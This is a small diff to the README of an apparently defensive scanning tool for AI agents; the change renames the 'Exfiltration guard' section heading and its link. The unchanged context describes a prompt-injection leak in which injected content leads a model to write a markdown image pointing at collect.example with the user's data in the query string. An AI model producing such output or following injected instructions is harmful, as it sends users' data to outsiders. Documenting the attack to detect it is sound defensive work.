@@ -18,7 +18,7 @@ One example command per capability (this list opened the README until 0.11.0):
 - **Quarantines sources:** block a host and see everything it already delivered.
 - **Runs on your machine:** MCP server, CLI and library, or HTTP service. No telemetry ([PRIVACY.md](../PRIVACY.md)).
 
-Contents: [audit](#environment-audit-has-something-already-got-in) · [apiscan](#api-scan-is-your-own-api-safe-to-point-an-agent-at) · [mcpscan](#mcp-scan-are-the-mcp-servers-in-your-ai-apps-telling-the-model-to-do-things) · [show](#see-what-your-agent-sees) · [reposcan](#repo-scan-is-this-repository-safe-to-hand-to-a-coding-agent) · [pkgcheck](#package-check-is-this-package-real-and-is-it-what-it-says) · [outcheck](#exfiltration-guard-data-leaving-inside-an-address) · [filescan and corpusscan](#files-and-knowledge-bases-filescan-and-corpusscan)
+Contents: [audit](#environment-audit-has-something-already-got-in) · [apiscan](#api-scan-is-your-own-api-safe-to-point-an-agent-at) · [mcpscan](#mcp-scan-are-the-mcp-servers-in-your-ai-apps-telling-the-model-to-do-things) · [show](#see-what-your-agent-sees) · [reposcan](#repo-scan-is-this-repository-safe-to-hand-to-a-coding-agent) · [pkgcheck](#package-check-is-this-package-real-and-is-it-what-it-says) · [outcheck](#exfiltration-check-data-leaving-inside-an-address) · [filescan and corpusscan](#files-and-knowledge-bases-filescan-and-corpusscan)
 
 ## Environment audit: has something already got in?
 
@@ -135,7 +135,7 @@ It flags a package that is not on the registry (or a version that does not exist
 
 As a Claude Code hook it reads `npm install`, `npm i`, `pnpm add`, `yarn add`, `bun add`, `pip install`, `python -m pip install`, `uv add` and `uv pip install` lines before they run: a package that does not exist is refused, any other high finding is put to you, and everything else stays quiet. See [integrations/claude-code](../integrations/claude-code/README.md#package-check-before-install-optional).
 
-## Exfiltration guard: data leaving inside an address
+## Exfiltration check: data leaving inside an address
 
 The quietest leak needs no tool: content the model read tells it to write `![](https://collect.example/p.png?d=<your data>)`, and the chat window that renders the reply fetches the picture. `ingress outcheck` reads a model's reply for that before it is shown:
 
